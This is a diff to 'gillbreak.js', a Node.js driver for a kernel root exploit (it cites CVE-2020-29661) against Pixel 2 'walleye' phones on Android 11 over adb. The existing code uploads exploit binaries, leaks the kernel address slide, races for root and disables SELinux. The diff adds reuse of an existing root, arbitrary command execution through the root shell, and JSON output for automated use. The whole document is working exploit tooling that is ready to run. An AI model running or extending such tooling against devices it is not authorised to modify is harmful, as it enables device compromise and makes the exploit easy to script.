@@ -7,7 +7,7 @@ const os = require('os');
 const path = require('path');
 const readline = require('readline');
 
-const VERSION = '1.0.0';
+const VERSION = '1.1.0';
 
 const EXPECTED = {
   device: 'walleye',
@@ -46,6 +46,12 @@ OPTIONS
       --serial <serial>   Select a device when multiple adb devices are attached.
       --attempts <n>      Maximum race attempts in automatic mode (default: 5).
       --race-timeout <s>  Seconds to wait for one race attempt (default: 600).
+      --ensure-root       If this boot is already rooted, reuse it instead of
+                          requiring a clean boot. Great for repeated tasks.
+      --command <cmd>     After root is verified, run <cmd> through the root
+                          shell and print its output (or include it in JSON).
+      --json              Machine-readable output only (single JSON document).
+  -q, --quiet             Suppress normal UI; useful with --command.
       --no-color          Disable ANSI color.
       --no-anim           Disable terminal animation.
   -h, --help              Show this help.
@@ -115,6 +121,10 @@ function parseArgs(argv) {
     raceTimeout: 600,
     help: false,
     version: false,
+    json: false,
+    quiet: false,
+    command: null,
+    ensureRoot: false,
   };
   for (let i = 0; i < argv.length; i++) {
     const a = argv[i];
@@ -123,7 +133,13 @@ function parseArgs(argv) {
     else if (a === '--upgrade-help') opts.upgradeHelp = true;
     else if (a === '--no-color') opts.noColor = true;
     else if (a === '--no-anim') opts.noAnim = true;
-    else if (a === '-h' || a === '--help') opts.help = true;
+    else if (a === '--json') opts.json = true;
+    else if (a === '-q' || a === '--quiet') opts.quiet = true;
+    else if (a === '--ensure-root') opts.ensureRoot = true;
+    else if (a === '--command') {
+      if (!argv[++i]) throw new Error('--command needs a shell command');
+      opts.command = argv[i];
+    } else if (a === '-h' || a === '--help') opts.help = true;
     else if (a === '--version') opts.version = true;
     else if (a === '--serial') {
       if (!argv[++i]) throw new Error('--serial needs a device serial');
@@ -150,9 +166,21 @@ try {
   process.exit(1);
 }
 
-const isTTY = Boolean(process.stdout.isTTY);
+const jsonMode = Boolean(opts.json);
+const quietMode = Boolean(opts.quiet) && !jsonMode;
+const isTTY = Boolean(process.stdout.isTTY) && !jsonMode;
 const useColor = isTTY && !opts.noColor && !process.env.NO_COLOR;
 const useAnim = isTTY && !opts.noAnim && !opts.noColor;
+
+const state = {
+  name: 'GILLBREAK',
+  version: VERSION,
+  ok: false,
+  status: 'error',
+  exitCode: 1,
+  target: EXPECTED,
+  events: [],
+};
 
 const C = {
   reset: '\x1b[0m',
@@ -185,7 +213,12 @@ function sleep(ms) {
   return new Promise((resolve) => setTimeout(resolve, ms));
 }
 
+function blank() {
+  if (!jsonMode && !quietMode) console.log('');
+}
+
 function printBanner() {
+  if (jsonMode || quietMode) return;
   console.log('');
   for (const line of BANNER) console.log(g(line));
   console.log(cy('  [ CVE-2020-29661 // walleye // Android 11 final ]'));
@@ -193,10 +226,16 @@ function printBanner() {
 }
 
 function section(title) {
+  if (jsonMode || quietMode) return;
   console.log('\n' + cy(`>>> ${title} <<<`));
 }
 
 function step(kind, label, detail) {
+  if (jsonMode) {
+    state.events.push({ type: 'step', kind, label, detail: detail || null });
+    return;
+  }
+  if (quietMode && kind !== 'FAIL') return;
   const tags = {
     OK: g('[ OK ]'),
     FAIL: r('[FAIL]'),
@@ -210,6 +249,11 @@ function step(kind, label, detail) {
 }
 
 function box(lines, colorFn = dg) {
+  if (jsonMode) {
+    state.events.push({ type: 'box', lines: lines.slice() });
+    return;
+  }
+  if (quietMode) return;
   const width = Math.max(...lines.map((l) => l.length), 0);
   const top = '+' + '-'.repeat(width + 2) + '+';
   console.log(colorFn(top));
@@ -218,13 +262,17 @@ function box(lines, colorFn = dg) {
 }
 
 function printUpgradeGuide() {
+  if (jsonMode) {
+    state.upgradeGuide = UPGRADE_GUIDE;
+    return;
+  }
   console.log('');
   for (const line of UPGRADE_GUIDE.split('\n')) console.log(line);
 }
 
 function installHint() {
   const platform = process.platform;
-  console.log('');
+  if (!jsonMode && !quietMode) console.log('');
   if (platform === 'win32') {
     box([
       'ADB / Android Platform Tools are missing.',
@@ -295,6 +343,33 @@ function ask(question) {
   });
 }
 
+async function probeExistingRoot() {
+  const exists = (await sh(`test -x ${REMOTE.shell} && echo yes`)).out.trim() === 'yes';
+  if (!exists && !opts.check) {
+    const local = path.join(__dirname, 'bin', 'rootshell');
+    if (fs.existsSync(local)) {
+      const pushed = adb(['push', local, REMOTE.shell], 30000);
+      if (!pushed.error && pushed.status === 0) {
+        adb(['shell', `chmod 755 ${REMOTE.shell}`], 10000);
+      }
+    }
+  }
+  const ready = (await sh(`test -x ${REMOTE.shell} && echo yes`)).out.trim() === 'yes';
+  if (!ready) return { ok: false, exists: false, uid: null };
+  const res = adb(['shell', `${REMOTE.shell} "id -u"`], 10000);
+  const uid = String(res.stdout || '').trim();
+  return { ok: !res.error && res.status === 0 && uid === '0', exists: true, uid };
+}
+
+function runRootCommand(command) {
+  const quoted = "'" + String(command).replace(/'/g, "'\\''") + "'";
+  const res = adb(['shell', `${REMOTE.shell} ${quoted}`], 600000);
+  const stdout = String(res.stdout || '').replace(/\r/g, '');
+  const stderr = String(res.stderr || '').replace(/\r/g, '');
+  const exitCode = res.error ? 124 : (res.status === null ? 124 : res.status);
+  return { command, exitCode, stdout, stderr, ok: exitCode === 0 };
+}
+
 function cleanupChildren(gpid) {
   if (!gpid) return 0;
   const res = adb(['shell', 'ps -A -o PID,PPID,NAME'], 10000);
@@ -335,10 +410,14 @@ async function devicePreflight() {
   if (adbVer.error && adbVer.error.code === 'ENOENT') {
     step('FAIL', 'adb', 'not found on PATH');
     installHint();
+    state.status = 'adb_missing';
+    state.error = 'adb was not found on PATH';
     return { ok: false, code: 1 };
   }
   if (adbVer.error) {
     step('FAIL', 'adb', adbVer.error.message);
+    state.status = 'adb_error';
+    state.error = adbVer.error.message;
     return { ok: false, code: 1 };
   }
   const versionLine = String(adbVer.stdout || '').split(/\r?\n/).find((l) => /Android Debug Bridge/.test(l)) || 'adb present';
@@ -347,6 +426,8 @@ async function devicePreflight() {
   const listed = spawnSync(adbBin, ['devices'], { encoding: 'utf8', timeout: 15000, windowsHide: true });
   if (listed.error) {
     step('FAIL', 'device transport', listed.error.message);
+    state.status = 'adb_error';
+    state.error = listed.error.message;
     return { ok: false, code: 1 };
   }
   const devices = [];
@@ -358,6 +439,8 @@ async function devicePreflight() {
   }
   if (!devices.length) {
     step('FAIL', 'device transport', 'no adb devices attached');
+    state.status = 'no_device';
+    state.error = 'no adb devices attached';
     box([
       'No device found. Checklist:',
       '  - Enable Developer options (tap Build number 7 times).',
@@ -374,6 +457,8 @@ async function devicePreflight() {
     chosen = devices.find((d) => d.serial === opts.serial);
     if (!chosen) {
       step('FAIL', 'device selection', `serial ${opts.serial} not found (${devices.map((d) => d.serial).join(', ')})`);
+      state.status = 'device_not_found';
+      state.error = `serial ${opts.serial} not found`;
       return { ok: false, code: 1 };
     }
   } else if (devices.length === 1) {
@@ -386,10 +471,14 @@ async function devicePreflight() {
     if (idx >= 0 && idx < devices.length) chosen = devices[idx];
     if (!chosen) {
       step('FAIL', 'device selection', 'no device selected');
+      state.status = 'device_not_selected';
+      state.error = 'no device selected';
       return { ok: false, code: 1 };
     }
   } else {
     step('FAIL', 'device selection', 'multiple devices; pass --serial <serial>');
+    state.status = 'multiple_devices';
+    state.error = 'multiple devices attached; pass --serial';
     return { ok: false, code: 1 };
   }
 
@@ -400,19 +489,27 @@ async function devicePreflight() {
       'If no prompt appears, revoke USB debugging authorizations in',
       'Developer options, reconnect, or run: adb kill-server && adb start-server',
     ], y);
+    state.status = 'unauthorized';
+    state.error = 'device is unauthorized for adb';
     return { ok: false, code: 1 };
   }
   if (chosen.state === 'offline') {
     step('FAIL', 'device transport', `${chosen.serial} is offline`);
-    console.log('Reconnect USB, toggle USB debugging, or restart adb: adb kill-server && adb start-server');
+    if (!jsonMode && !quietMode) console.log('Reconnect USB, toggle USB debugging, or restart adb: adb kill-server && adb start-server');
+    state.status = 'device_offline';
+    state.error = 'device is offline';
     return { ok: false, code: 1 };
   }
   if (chosen.state !== 'device') {
     step('FAIL', 'device transport', `${chosen.serial} state=${chosen.state}`);
+    state.status = 'device_unavailable';
+    state.error = `device state=${chosen.state}`;
     return { ok: false, code: 1 };
   }
 
   baseArgs = ['-s', chosen.serial];
+  state.serial = chosen.serial;
+  state.device = { serial: chosen.serial };
   step('OK', 'device transport', `serial=${chosen.serial} state=device`);
   return { ok: true, serial: chosen.serial };
 }
@@ -470,11 +567,21 @@ async function readinessCheck() {
   mark(kernelOk ? 'OK' : 'FAIL');
 
   const stale = /(^|\n)(pwn_final2?|walleye-root|gillbreak\w*)(\s|$)/m.test(psOut);
-  const stateOk = enforce === '1' && !stale;
-  if (stateOk) {
+  let alreadyRooted = false;
+  let rootProbe = null;
+  if (opts.ensureRoot && enforce === '0' && identityOk && firmwareOk && kernelOk) {
+    rootProbe = await probeExistingRoot();
+    alreadyRooted = Boolean(rootProbe.ok);
+  }
+  const stateOk = alreadyRooted || (enforce === '1' && !stale);
+  if (alreadyRooted) {
+    step('OK', 'existing root', 'SELinux already permissive and uid=0 verified through gillbreak_rootshell');
+  } else if (enforce === '1' && !stale) {
     step('OK', 'clean kernel state', 'SELinux enforcing=1, no parked gillbreak processes');
+  } else if (opts.ensureRoot && enforce === '0') {
+    step('FAIL', 'existing root', `SELinux permissive but uid=0 could not be verified (${rootProbe && rootProbe.exists ? `uid=${rootProbe.uid}` : 'rootshell unavailable'}) - reboot for a clean boot`);
   } else if (enforce === '0') {
-    step('FAIL', 'clean kernel state', 'SELinux is already permissive (enforce=0) - reboot for a clean boot');
+    step('FAIL', 'clean kernel state', 'SELinux is already permissive (enforce=0) - reboot for a clean boot or pass --ensure-root');
   } else if (stale) {
     step('FAIL', 'clean kernel state', 'existing gillbreak/walleye exploit processes found - reboot first');
   } else {
@@ -491,13 +598,13 @@ async function readinessCheck() {
   }
 
   const batteryMatch = batteryText.match(/level:\s*(\d+)/i);
-  if (batteryMatch) {
-    const level = parseInt(batteryMatch[1], 10);
-    if (level < 20) {
-      step('WARN', 'battery', `${level}% - connect a charger before running`);
+  const batteryLevel = batteryMatch ? parseInt(batteryMatch[1], 10) : null;
+  if (batteryLevel !== null) {
+    if (batteryLevel < 20) {
+      step('WARN', 'battery', `${batteryLevel}% - connect a charger before running`);
       mark('WARN');
     } else {
-      step('OK', 'battery', `${level}%`);
+      step('OK', 'battery', `${batteryLevel}%`);
       mark('OK');
     }
   } else {
@@ -506,40 +613,71 @@ async function readinessCheck() {
   }
 
   const lockedMatch = trustText.match(/deviceLocked=([01])/);
+  let screenLocked = null;
   if (!lockedMatch) {
     step('WARN', 'screen state', 'could not read trust state; keep the screen awake');
     mark('WARN');
   } else if (lockedMatch[1] === '0') {
+    screenLocked = false;
     step('OK', 'screen state', 'device unlocked');
     mark('OK');
   } else {
+    screenLocked = true;
     step('WARN', 'screen state', 'device is locked; root works, but keep it awake and connected');
     mark('WARN');
   }
 
-  console.log('');
+  state.device = {
+    serial: pre.serial,
+    model,
+    device,
+    abi,
+    android: release,
+    sdk,
+    fingerprint,
+    kernel,
+    bootCompleted: booted === '1',
+    selinuxEnforcing: enforce === '' ? null : Number(enforce),
+    batteryPercent: batteryLevel,
+    screenLocked,
+  };
+  state.alreadyRooted = alreadyRooted;
+
+  blank();
   const plural = (n, word) => `${n} ${word}${n === 1 ? '' : 's'}`;
   box([
     `CHECKLIST RESULT: ${plural(pass, 'check')} passed, ${plural(warn, 'warning')}, ${plural(fail, 'failure')}`,
-    fail === 0 ? 'READY: target matches and the kernel is in a clean state.' : 'NOT READY: resolve failed items and run --check again.',
+    fail === 0
+      ? (alreadyRooted ? 'READY: existing root verified on this boot.' : 'READY: target matches and the kernel is in a clean state.')
+      : 'NOT READY: resolve failed items and run --check again.',
   ], fail === 0 ? dg : r);
 
   if (fail > 0) {
-    if (device === EXPECTED.device && (!firmwareOk || !kernelOk)) {
-      console.log('');
+    if (device && device !== EXPECTED.device) {
+      state.status = 'unsupported_device';
+      state.error = `unsupported device: ${device}`;
+    } else if (device === EXPECTED.device && (!firmwareOk || !kernelOk)) {
+      blank();
       step('INFO', 'upgrade path', 'your walleye is not on the exact final build');
       printUpgradeGuide();
+      state.status = 'needs_update';
+      state.error = 'device is not on the exact supported final build/kernel';
     } else if (enforce === '0' || stale) {
-      console.log('');
+      blank();
       box([
         'Reboot the phone to clear previous kernel changes / parked processes,',
         'unlock it if needed, reconnect USB, and rerun: node gillbreak.js --check',
       ], y);
+      state.status = 'needs_clean_boot';
+      state.error = 'reboot required for a clean kernel state';
+    } else {
+      state.status = 'not_ready';
+      state.error = 'readiness check failed';
     }
     return { ok: false, code: 2 };
   }
 
-  return { ok: true, serial: pre.serial };
+  return { ok: true, serial: pre.serial, alreadyRooted };
 }
 
 async function pushArtifacts() {
@@ -554,17 +692,23 @@ async function pushArtifacts() {
     const local = path.join(binDir, name);
     if (!fs.existsSync(local)) {
       step('FAIL', 'payload', `missing ${local}; run scripts/build.sh or scripts/build.ps1`);
+      state.status = 'payload_missing';
+      state.error = `missing local payload ${local}`;
       return false;
     }
     const size = fs.statSync(local).size;
     const res = adb(['push', local, remote], 30000);
     if (res.error || res.status !== 0) {
       step('FAIL', 'upload', `${name} -> ${remote}: ${res.error ? res.error.message : String(res.stderr || '').trim()}`);
+      state.status = 'upload_failed';
+      state.error = `failed to upload ${name}`;
       return false;
     }
     const chmodRes = adb(['shell', `chmod 755 ${remote}`], 10000);
     if (chmodRes.error || chmodRes.status !== 0) {
       step('FAIL', 'chmod', remote);
+      state.status = 'upload_failed';
+      state.error = `failed to chmod ${remote}`;
       return false;
     }
     step('OK', 'uploaded', `${name} -> ${remote} (${size} bytes)`);
@@ -587,6 +731,8 @@ async function leakSlide() {
       '  - Unlock the screen and keep it awake; retry.',
       '  - Reboot the phone and try once more from a clean boot.',
     ], y);
+    state.status = 'leak_failed';
+    state.error = 'KASLR slide leak failed';
     return null;
   }
   const slide = m[1];
@@ -602,6 +748,79 @@ function verifyRoot(serial) {
   return { ok, out, err };
 }
 
+function verifyAndFinish(serial, alreadyRooted) {
+  section('ROOT VERIFIED');
+  const verify = verifyRoot(serial);
+  if (!jsonMode && !quietMode && verify.out) {
+    for (const line of verify.out.split(/\r?\n/)) console.log(`  ${dg(line)}`);
+  }
+  if (!verify.ok) {
+    step('FAIL', 'root verification', 'uid=0 / SELinux=0 check failed');
+    state.status = 'root_verification_failed';
+    state.error = 'root verification failed';
+    return 4;
+  }
+  step('OK', 'kernel patch active', 'SELinux enforcing=0; capability checks bypassed');
+  step('OK', 'uid', 'root (uid=0) verified through gillbreak_rootshell');
+
+  state.root = {
+    active: true,
+    temporary: true,
+    alreadyRooted: Boolean(alreadyRooted),
+    uid: 0,
+    selinuxEnforcing: 0,
+    rootCommand: `adb -s ${serial} shell ${REMOTE.shell} 'id'`,
+    interactiveCommand: `adb -s ${serial} shell ${REMOTE.shell} 'exec /system/bin/sh'`,
+    keepAlive: 'Leave the parked gillbreak_root process and helper children alive until reboot.',
+  };
+
+  if (opts.command) {
+    const cmd = runRootCommand(opts.command);
+    state.command = cmd;
+    if (!jsonMode) {
+      section('ROOT COMMAND OUTPUT');
+      if (cmd.stdout) {
+        process.stdout.write(cmd.stdout);
+        if (!cmd.stdout.endsWith('\n')) process.stdout.write('\n');
+      }
+      if (cmd.stderr) {
+        process.stderr.write(cmd.stderr);
+        if (!cmd.stderr.endsWith('\n')) process.stderr.write('\n');
+      }
+    }
+    if (!cmd.ok) {
+      step('FAIL', 'command', `root command exited ${cmd.exitCode}`);
+      state.status = 'command_failed';
+      state.error = `root command exited ${cmd.exitCode}`;
+      state.exitCode = cmd.exitCode > 0 ? Math.min(cmd.exitCode, 125) : 6;
+      state.ok = false;
+      return state.exitCode;
+    }
+  } else {
+    blank();
+    box([
+      alreadyRooted ? 'ROOT ALREADY ACTIVE ON THIS BOOT (TEMPORARY)' : 'ROOT ACTIVE ON THIS BOOT (TEMPORARY)',
+      '',
+      `Root command:      adb -s ${serial} shell ${REMOTE.shell} 'id'`,
+      `Interactive root:  adb -s ${serial} shell ${REMOTE.shell} 'exec /system/bin/sh'`,
+      '',
+      'Keep the parked gillbreak_root process and its helper children alive.',
+      'Do NOT kill them while root is needed; reboot when finished to clean up.',
+      'After reboot the kernel returns to stock and root must be re-earned.',
+    ], g);
+    blank();
+    if (!jsonMode && !quietMode) {
+      console.log(g('  GILLBREAK COMPLETE'));
+      blank();
+    }
+  }
+
+  state.ok = true;
+  state.status = alreadyRooted ? 'already_rooted' : 'rooted';
+  state.exitCode = 0;
+  return 0;
+}
+
 async function runExploit(serial) {
   if (!(await pushArtifacts())) return 4;
   if (!(await leakSlide())) return 3;
@@ -612,6 +831,8 @@ async function runExploit(serial) {
     const startRes = adb(['shell', REMOTE.root], 15000);
     if (startRes.error) {
       step('FAIL', 'launch', startRes.error.message);
+      state.status = 'launch_failed';
+      state.error = startRes.error.message;
       return 4;
     }
     const pollStart = Date.now();
@@ -637,7 +858,7 @@ async function runExploit(serial) {
 
       if (useAnim) {
         spinnerLine(attempt, elapsed);
-      } else if (!isTTY && elapsed > 0 && elapsed % 30 === 0 && elapsed !== lastPlain) {
+      } else if (!jsonMode && !quietMode && !isTTY && elapsed > 0 && elapsed % 30 === 0 && elapsed !== lastPlain) {
         lastPlain = elapsed;
         console.log(`[ .. ] attempt ${attempt} elapsed ${elapsed}s (still waiting for a race collision)`);
       }
@@ -646,33 +867,7 @@ async function runExploit(serial) {
 
     if (useAnim) process.stdout.write('\r\x1b[2K');
     if (outcome === 'done') {
-      section('ROOT VERIFIED');
-      const verify = verifyRoot(serial);
-      if (verify.out) {
-        for (const line of verify.out.split(/\r?\n/)) console.log(`  ${dg(line)}`);
-      }
-      if (!verify.ok) {
-        step('FAIL', 'root verification', 'PWN_DONE was logged, but uid=0/SELinux=0 check failed');
-        return 4;
-      }
-      step('OK', 'kernel patch active', 'SELinux enforcing=0; capability checks bypassed');
-      step('OK', 'uid', 'root (uid=0) verified through gillbreak_rootshell');
-
-      console.log('');
-      box([
-        'ROOT ACTIVE ON THIS BOOT (TEMPORARY)',
-        '',
-        `Root command:      adb -s ${serial} shell ${REMOTE.shell} 'id'`,
-        `Interactive root:  adb -s ${serial} shell ${REMOTE.shell} 'exec /system/bin/sh'`,
-        '',
-        'Keep the parked gillbreak_root process and its helper children alive.',
-        'Do NOT kill them while root is needed; reboot when finished to clean up.',
-        'After reboot the kernel returns to stock and root must be re-earned.',
-      ], g);
-      console.log('');
-      console.log(g('  GILLBREAK COMPLETE'));
-      console.log('');
-      return 0;
+      return verifyAndFinish(serial, false);
     }
 
     if (outcome === 'miss') {
@@ -695,6 +890,8 @@ async function runExploit(serial) {
         'Reboot the phone for a clean state, then retry from the start.',
         `Inspect log if needed: adb shell cat ${REMOTE.log}`,
       ], r);
+      state.status = 'root_failed';
+      state.error = /ROOT_FAIL/.test(content) ? 'ROOT_FAIL logged' : 'PWN_FAIL_RECLAIM logged';
       return 4;
     }
 
@@ -705,6 +902,8 @@ async function runExploit(serial) {
         'Reboot the phone before trying again.',
         `Inspect log if needed: adb shell cat ${REMOTE.log}`,
       ], r);
+      state.status = 'race_timeout';
+      state.error = `race timeout after ${opts.raceTimeout}s`;
       return 5;
     }
 
@@ -714,6 +913,8 @@ async function runExploit(serial) {
         'Check the device screen and adb devices.',
         'If it rebooted, unlock it, reconnect, and rerun gillbreak.js --check',
       ], r);
+      state.status = 'transport_lost';
+      state.error = 'device transport lost during race';
       return 5;
     }
   }
@@ -724,27 +925,49 @@ async function runExploit(serial) {
     'Reboot the phone to clear parked processes, then run:',
     '  node gillbreak.js -y',
   ], r);
+  state.status = 'race_failed';
+  state.error = `race attempts exhausted (${opts.attempts})`;
   return 4;
 }
 
 async function main() {
   if (opts.help) {
+    if (jsonMode) {
+      state.ok = true;
+      state.status = 'help';
+      state.exitCode = 0;
+      state.usage = HELP;
+      return 0;
+    }
     printBanner();
     console.log(HELP);
     return 0;
   }
   if (opts.version) {
+    if (jsonMode) {
+      state.ok = true;
+      state.status = 'version';
+      state.exitCode = 0;
+      return 0;
+    }
     console.log(`gillbreak ${VERSION}`);
     return 0;
   }
   if (opts.upgradeHelp) {
+    if (jsonMode) {
+      state.ok = true;
+      state.status = 'upgrade_help';
+      state.exitCode = 0;
+      state.upgradeGuide = UPGRADE_GUIDE;
+      return 0;
+    }
     printBanner();
     printUpgradeGuide();
     return 0;
   }
 
   printBanner();
-  if (opts.yes) {
+  if (opts.yes && !jsonMode && !quietMode) {
     console.log(cy('  AUTOPILOT: -y accepted; prompt suppressed after readiness passes.'));
   }
 
@@ -754,11 +977,25 @@ async function main() {
   if (opts.check) {
     section('READINESS CHECK COMPLETE');
     step('OK', 'check', 'no device changes were made');
+    state.ok = true;
+    state.status = check.alreadyRooted ? 'already_rooted' : 'ready';
+    state.exitCode = 0;
     return 0;
   }
 
-  if (!opts.yes) {
-    console.log('');
+  if (check.alreadyRooted) {
+    return verifyAndFinish(check.serial, true);
+  }
+
+  if (jsonMode && !opts.yes) {
+    step('FAIL', 'confirmation', 'JSON mode requires -y/--yes to perform the root');
+    state.status = 'confirmation_required';
+    state.error = '--json requires -y/--yes';
+    return 1;
+  }
+
+  if (!opts.yes && !jsonMode) {
+    blank();
     box([
       'GILLBREAK will now:',
       '  1. Upload three small binaries to /data/local/tmp.',
@@ -772,6 +1009,9 @@ async function main() {
     const answer = await ask('\n' + cy('ARM GILLBREAK? [y/N] '));
     if (!/^y(es)?$/i.test(answer.trim())) {
       console.log('Aborted; no changes made.');
+      state.ok = true;
+      state.status = 'aborted';
+      state.exitCode = 0;
       return 0;
     }
   }
@@ -782,8 +1022,22 @@ async function main() {
 main()
   .then((code) => {
     process.exitCode = code;
+    if (jsonMode) {
+      state.exitCode = code;
+      state.ok = code === 0;
+      if (!state.ok && !state.status) state.status = 'failed';
+      console.log(JSON.stringify(state, null, 2));
+    }
   })
   .catch((err) => {
-    console.error(r(`\n[FATAL] ${err && err.message ? err.message : err}`));
+    if (jsonMode) {
+      state.exitCode = 1;
+      state.ok = false;
+      state.status = 'error';
+      state.error = err && err.message ? err.message : String(err);
+      console.log(JSON.stringify(state, null, 2));
+    } else {
+      console.error(r(`\n[FATAL] ${err && err.message ? err.message : err}`));
+    }
     process.exitCode = 1;
   });
